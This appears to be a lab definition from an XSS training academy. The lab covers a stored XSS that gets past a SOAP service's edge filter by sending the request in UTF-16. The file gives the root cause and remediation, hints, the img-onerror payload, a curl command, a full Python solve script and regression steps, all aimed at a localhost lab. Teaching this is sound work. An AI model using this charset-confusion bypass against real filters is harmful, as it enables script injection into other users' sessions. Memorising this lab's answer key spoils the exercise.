@@ -1,0 +1,296 @@
+id: soap-helpdesk-utf16
+order: 65
+title: UTF-16 past the helpdesk sync's edge rules
+category: soap-api
+technique: stored
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/HelpdeskSync
+  docs: /soap/HelpdeskSync?wsdl
+difficulty: very-hard
+summary: Carrier partners raise partner tickets in NexaConnect from their own helpdesks over SOAP. Edge rules look at every request first.
+description: |
+  Carrier partners raise **partner tickets** from their own helpdesk tools through the **HelpdeskSync** SOAP service;
+  everyone in the workspace sees them under **Support › Partner tickets**, formatted the way the partner's helpdesk
+  sent them. Every HelpdeskSync request passes edge rules first, and the rules refuse markup in any form XML can
+  spell it.
+
+  Make script run when **Priya Shah** opens **Partner tickets** (`/support/partner-tickets`).
+application:
+  feature: Partner tickets (Support › Partner tickets)
+  route: /support/partner-tickets
+  method: POST /soap/HelpdeskSync SubmitPartnerTicket (edge rules, then the SOAP stack) → GET /support/partner-tickets
+vulnerable_input:
+  source: SOAP body of HelpdeskSync SubmitPartnerTicket, read in the charset of the Content-Type
+  name: Ticket/Subject
+output_context: HTML element content (server-rendered table cell)
+sink: support/partner-tickets.ejs — <td class="partner-ticket-subject"><%- t.subjectHtml %></td> from partnerSubjectHtml() in src/routes/partner-tickets.js
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-172
+    name: Encoding Error
+  - id: CWE-180
+    name: 'Incorrect Behavior Order: Validate Before Canonicalize'
+learning_objectives:
+- Tell an edge filter that reads bytes from a service that reads characters.
+- Use the charset parameter of the Content-Type to change what the filter sees.
+- Encode an XML request in UTF-16 and keep it well-formed.
+prerequisites:
+- Completed "CDATA past the directory sync's markup check".
+- Completed "Namespace confusion between the XML sanitizer and the page".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views Support › Partner tickets.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/support/partner-tickets$
+  victim_steps:
+  - login: victim
+  - goto: /support/partner-tickets
+  - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-helpdesk-utf16). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-helpdesk-utf16", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/soap/helpdesk.js
+  - services/app/src/routes/partner-tickets.js
+  region: lab:soap-helpdesk-utf16
+  vulnerable: The edge rules search the request bytes read as ASCII-compatible text; the SOAP stack then decodes the body in the charset the Content-Type names. The Partner tickets page prints the subject as stored.
+  secure: The body is decoded once, in the declared charset, and the edge rules inspect the decoded text the service parses; the page HTML-encodes the subject.
+  secure_reference: services/app/src/soap/helpdesk.js and services/app/src/routes/partner-tickets.js (#region lab:soap-helpdesk-utf16, secure branches)
+  data_flow:
+  - 'Source: POST /soap/HelpdeskSync, Content-Type: text/xml; charset=utf-16, body in UTF-16 (each character two bytes)'
+  - 'Filter: edgeFindsMarkup(body.toString("latin1")) — the field regex and the &lt; / &#60; / CDATA / on…= patterns never match bytes with a zero after every character'
+  - 'Decoding: new TextDecoder("utf-16").decode(body) → the XML text; &lt;img …&gt; in Subject is the text <img …>'
+  - 'Storage: partner_tickets.subject'
+  - 'Sink: /support/partner-tickets prints the subject raw in the table'
+  root_cause: |
+    The filter and the service read different representations of the same request. The edge looked at bytes as if
+    they were ASCII text; the service honoured the charset parameter. Anything the filter cannot read, it cannot block.
+  remediation: |
+    Decode the request once, in the declared charset (or refuse charsets you do not expect), and run every check on
+    the decoded text the service will use. Encode values at output: the subject is text, not HTML.
+hints:
+- The edge rules answer 403 with a JSON body; the service answers SOAP faults. Which one are you talking to?
+- Try every way XML can spell a < in the subject. Then ask how the edge reads the request, and how the service does.
+- The Content-Type of a SOAP 1.1 request can name a charset. XML parsers support more than one.
+solution:
+  payload: 'Content-Type: text/xml; charset=utf-16 and the envelope encoded in UTF-16, with <Subject>&lt;img src=x onerror=alert(document.domain)&gt;</Subject>'
+  walkthrough: |
+    1. Read the WSDL (`/soap/HelpdeskSync?wsdl`): `SubmitPartnerTicket` takes `Partner`, `Subject` (up to 120
+       characters) and `Description`. Sign in with a WS-Security UsernameToken (your account and password).
+    2. Probe the subject. `PODs missing` → `200`, ticket `PT-1003`. `&lt;b&gt;x&lt;/b&gt;`, `&#60;b>x`, a CDATA
+       section, `onerror=` and `javascript:` → `403 {"error":{"code":"request_blocked",…}}`: a JSON answer, not a
+       SOAP fault. That is the edge, not the service.
+    3. The edge reads the request bytes. The service decodes them in the charset of the `Content-Type`. Encode the
+       whole envelope in UTF-16 and say so:
+       ```
+       curl -s http://localhost:8280/soap/HelpdeskSync -H 'Content-Type: text/xml; charset=utf-16' -H 'SOAPAction: "urn:halcyon-logistics:helpdesk-sync:v1/SubmitPartnerTicket"' --data-binary @ticket-utf16.xml
+       ```
+       where `ticket-utf16.xml` is the envelope below saved as UTF-16 (`iconv -f utf-8 -t utf-16`):
+       ```xml
+       <?xml version="1.0" encoding="utf-16"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+         <soap:Body>
+       <SubmitPartnerTicket xmlns="urn:halcyon-logistics:helpdesk-sync:v1"><Ticket><Partner>Brightline Freight</Partner><Subject>&lt;img src=x onerror=alert(document.domain)&gt;</Subject><Description>See the subject.</Description></Ticket></SubmitPartnerTicket>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       → `200` and a ticket number: no pattern appears in bytes that have a zero after every character.
+    4. Open **Support › Partner tickets**: the subject is an image whose `onerror` runs. Run the victim simulation.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """UTF-16 past the helpdesk sync's edge rules: solution script.
+
+    Every HelpdeskSync request passes edge rules that refuse any XML spelling of markup in a ticket field. The rules
+    read the request bytes; the SOAP stack decodes them in the charset the Content-Type names. Sent as UTF-16, the
+    subject reaches the Partner tickets page as markup."""
+    LAB = 'soap-helpdesk-utf16'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    import html
+
+    WSSE = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd'
+    PASSWORD_TEXT = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText'
+    ENV = {'1.1': 'http://schemas.xmlsoap.org/soap/envelope/', '1.2': 'http://www.w3.org/2003/05/soap-envelope'}
+
+
+    def envelope(body, version='1.1', user='alex.rivera', encoding='utf-8', body_attrs=''):
+        """A SOAP envelope signed in with a WS-Security UsernameToken (account name and password)."""
+        return (f'<?xml version="1.0" encoding="{encoding}"?>\n'
+                f'<soap:Envelope xmlns:soap="{ENV[version]}">\n'
+                f'  <soap:Header><wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                f'<wsse:Password Type="{PASSWORD_TEXT}">{PASSWORD}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>\n'
+                f'  <soap:Body{body_attrs}>\n{body}\n  </soap:Body>\n</soap:Envelope>\n')
+
+
+    def soap_headers(action, version='1.1', charset='utf-8'):
+        if version == '1.1':
+            return {'Content-Type': f'text/xml; charset={charset}', 'SOAPAction': f'"{action}"'}
+        return {'Content-Type': f'application/soap+xml; charset={charset}; action="{action}"'}
+
+
+    def soap(session, path, action, body, version='1.1', **kw):
+        """POST one SOAP request; returns (HTTP status, answer text)."""
+        status, _, text, _ = session.send('POST', path, envelope(body, version, **kw), soap_headers(action, version))
+        return status, text
+
+
+    def field(text, name):
+        """The text of the first <name> element in a SOAP answer (or the fault string)."""
+        m = re.search(rf'<(?:[\w.-]+:)?{name}\b[^>]*>([^<]*)</', text)
+        return html.unescape(m.group(1)) if m else None
+
+
+    def fault(text):
+        return field(text, 'faultstring') or field(text, 'Text') or text[:200]
+
+    ACTION = 'urn:halcyon-logistics:helpdesk-sync:v1/SubmitPartnerTicket'
+    SUBJECT = "&lt;img src=x onerror=alert(document.domain)&gt;"
+
+
+    def ticket(subject):
+        return (f'<SubmitPartnerTicket xmlns="urn:halcyon-logistics:helpdesk-sync:v1"><Ticket>'
+                f'<Partner>Brightline Freight</Partner><Subject>{subject}</Subject><Description>See the subject.</Description>'
+                f'</Ticket></SubmitPartnerTicket>')
+
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. A plain subject is accepted; every XML spelling of < is blocked by the edge rules (403, not a SOAP fault).')
+    status, text = soap(alex, '/soap/HelpdeskSync', ACTION, ticket('PODs missing'))
+    print('   plain:', status, field(text, 'Number'))
+    for probe in ('&lt;b&gt;x&lt;/b&gt;', '&#60;b>x', '<![CDATA[<b>x</b>]]>'):
+        status, text = soap(alex, '/soap/HelpdeskSync', ACTION, ticket(probe))
+        print(f'   {probe!r}:', status, text[:80])
+
+    step('2. The same request in UTF-16: the edge reads bytes, the stack decodes the charset the Content-Type names.')
+    xml = envelope(ticket(SUBJECT), encoding='utf-16')
+    status, _, text, _ = alex.send('POST', '/soap/HelpdeskSync', xml.encode('utf-16'), soap_headers(ACTION, charset='utf-16'))
+    print('  ', status, 'ticket', field(text, 'Number'))
+
+    step('3. Priya opens Support > Partner tickets.')
+    hits = run_victim()
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /soap/HelpdeskSync
+  - fill:
+      selector: '#console-headers'
+      value: |-
+        Content-Type: text/xml; charset=utf-16
+        SOAPAction: "urn:halcyon-logistics:helpdesk-sync:v1/SubmitPartnerTicket"
+  - fill:
+      selector: '#console-body'
+      value: |-
+        <?xml version="1.0" encoding="utf-16"?>
+        <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+          <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+          <soap:Body>
+        <SubmitPartnerTicket xmlns="urn:halcyon-logistics:helpdesk-sync:v1"><Ticket><Partner>Brightline Freight</Partner><Subject>&lt;img src=x onerror=alert(document.domain)&gt;</Subject><Description>See the subject.</Description></Ticket></SubmitPartnerTicket>
+          </soap:Body>
+        </soap:Envelope>
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
